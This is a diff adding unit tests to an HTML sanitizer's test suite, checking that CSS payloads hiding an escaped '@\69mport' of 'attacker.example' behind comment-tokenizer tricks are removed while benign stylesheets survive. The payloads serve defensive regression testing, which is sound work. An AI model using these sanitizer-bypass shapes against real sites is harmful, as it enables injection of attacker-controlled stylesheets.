@@ -489,6 +489,41 @@ class CleanerTest(unittest.TestCase):
                 cleaned,
                 "%s  ->  %s" % (code, cleaned))
 
+    def test_import_survives_css_tokenizer_disagreement(self):
+        # Matching the CSS tokenizer exactly is fragile; these shapes make the
+        # comment scanner and the browser disagree about where a comment is, so
+        # _has_sneaky_javascript must fail closed and still drop the escaped
+        # @import (GHSA-v9qw follow-up).
+        imp = '@\\69mport url("https://attacker.example/x.css")'
+        payloads = [
+            '@x \\";@y "/*";%s;a{content:"*/"}' % imp,   # backslash-quote outside a string
+            '@x url(/*);%s;a{content:"*/"}' % imp,        # unquoted url() token with /*
+            '\n{}@charset "/*";%s;a{content:"*/"}' % imp,  # newline-terminated string
+        ]
+        for code in payloads:
+            out = clean_html('<style>%s</style>' % code)
+            self.assertNotIn('69mport', out, code)
+            self.assertNotIn('@import', out.lower(), code)
+
+    def test_comment_mentioning_scheme_keeps_the_rule(self):
+        # A comment that merely mentions a scheme or an (escaped) at-rule must
+        # only have the comment deleted, not the whole stylesheet (regression
+        # from the earlier fail-closed dual-view).
+        out = clean_html('<style>/* inline icons use data: URIs */'
+                         ' a{color:red}</style>')
+        self.assertIn('color:red', out)
+        self.assertIn('/* deleted */', out)
+        out = clean_html('<style>a{color:red} /* @\\69mport */</style>')
+        self.assertIn('color:red', out)
+
+    def test_benign_at_rules_are_preserved(self):
+        # The fail-closed @import check must not nuke ordinary stylesheets.
+        for css in ('@media screen{a{color:red}}',
+                    '@font-face{font-family:x;src:url(y.woff)}',
+                    'a{background:url(/img/x.png)}'):
+            out = clean_html('<style>%s</style>' % css)
+            self.assertNotIn('/* deleted */', out, css)
+
     def test_css_string_delimiters_do_not_break_comment_scan(self):
         # A real comment that merely contains a quote character must still be
         # recognised and dropped when it holds tag-like content.
